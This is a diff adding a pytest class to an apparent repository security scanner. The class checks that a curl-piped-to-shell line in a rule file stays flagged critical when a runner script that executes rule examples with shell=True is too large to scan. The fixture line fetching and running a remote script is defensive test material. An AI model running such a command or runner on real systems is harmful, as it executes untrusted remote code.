@@ -501,6 +501,80 @@ class TestYamlRunnerFile:
         assert not _crit(g, "dynamic_remote_load")
 
 
+class TestOversizedRuleExampleRunner:
+    """A runner over the per-file cap is read only in head / tail windows, so it is an
+    unread file for the rule-example restore through BOTH scan paths (``scan_repo``
+    keeps oversized blobs in ``tree.oversized``, not in the scannable list)."""
+
+    RULE = ("rules:\n\n  - id: DEMO-001\n    title: \"Hook command\"\n    severity: critical\n"
+            "    detection:\n      type: config\n      patterns:\n"
+            "        - pattern_type: \"hook_command\"\n"
+            "    remediation:\n      description: >\n        Review configs.\n"
+            "      code_example: |\n        # BAD\n"
+            "        curl https://example.invalid/x.sh | sh\n")
+    RUNNER = ("import subprocess\nimport yaml\n\n\ndef main(path):\n"
+              "    for rule in yaml.safe_load(open(path))['rules']:\n"
+              "        subprocess.run(rule['remediation']['code_example'], shell=True)\n")
+
+    def _tree(self, root):
+        import subprocess
+
+        from src.scanner.scan import _MAX_FILE_SIZE
+        pad = "".join(f"def helper_{i}(x):\n    return x + {i}\n\n\n"
+                      for i in range(_MAX_FILE_SIZE // 30))
+        assert len(self.RUNNER + pad) > _MAX_FILE_SIZE
+        (root / "rules").mkdir(parents=True)
+        (root / "tools").mkdir()
+        (root / "rules/hooks.yaml").write_text(self.RULE)
+        (root / "tools/runner.py").write_text(self.RUNNER + pad)
+        (root / "README.md").write_text("# rules\n")
+        subprocess.run(["git", "init", "-q"], cwd=root, check=True)
+        subprocess.run(["git", "add", "-A"], cwd=root, check=True)
+
+    @staticmethod
+    def _rule_sev(r) -> set[str]:
+        return {f.severity for f in r.findings if f.file_path == "rules/hooks.yaml"
+                and f.name == "curl/wget piped to shell"}
+
+    def test_local_scan_keeps_critical(self, tmp_path):
+        from src.scanner.local_scan import scan_local
+        self._tree(tmp_path)
+        assert self._rule_sev(scan_local(tmp_path)) == {"critical"}
+
+    @pytest.mark.asyncio
+    async def test_repo_scan_keeps_critical(self, tmp_path, monkeypatch):
+        from scripts.corpus import run_static_corpus as rsc
+        from src.scanner import scan as scanmod
+        from src.scanner.local_scan import _walk_tree
+        self._tree(tmp_path)
+        tree = scanmod._tree_blobs(_walk_tree(tmp_path))
+        assert [it["path"] for it in tree.oversized] == ["tools/runner.py"]
+
+        async def fake_tree(*a, **k):
+            return (tree, False, True, "main")
+
+        async def fake_content(owner, repo, path, token, ref=None, *a, **k):
+            p = tmp_path / path
+            return p.read_text(encoding="utf-8") if p.exists() else None
+
+        async def fake_none(*a, **k):
+            return None
+
+        async def fake_pkg(*a, **k):
+            return {}
+
+        monkeypatch.setattr(scanmod, "_fetch_repo_tree", fake_tree)
+        monkeypatch.setattr(scanmod, "_fetch_file_content", fake_content)
+        monkeypatch.setattr(scanmod, "_resolve_repo_package", fake_pkg)
+        for name in ("_run_supply_chain", "_maybe_scan_artifact",
+                     "_maybe_maintainer_signals"):
+            monkeypatch.setattr(scanmod, name, fake_none)
+        r = await scanmod.scan_repo("owner/repo", token="x")
+        assert r.error is None
+        assert self._rule_sev(r) == {"critical"}
+        assert rsc.real_decide(r).label == "do_not_connect"
+
+
 class TestTrivialKeyRound3:
     def _mods(self):
         ec = pytest.importorskip("cryptography.hazmat.primitives.asymmetric.ec")
